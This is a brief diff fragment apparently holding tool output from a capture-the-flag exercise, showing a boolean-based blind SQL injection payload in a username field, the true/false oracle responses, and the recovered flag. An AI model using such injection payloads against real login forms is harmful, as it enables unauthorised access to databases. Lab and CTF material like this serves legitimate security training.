@@ -1,0 +1,8 @@
+{"available":false}
+   <- TRUE
+{"available":true}
+   <- FALSE
+    Type: boolean-based blind
+    Payload: username=admin' AND 9306=9306 AND 'qxFN'='qxFN
+[13:10:18] [INFO] retrieved: FLAG{one_bit_at_a_time}
+[+] FLAG: FLAG{one_bit_at_a_time}
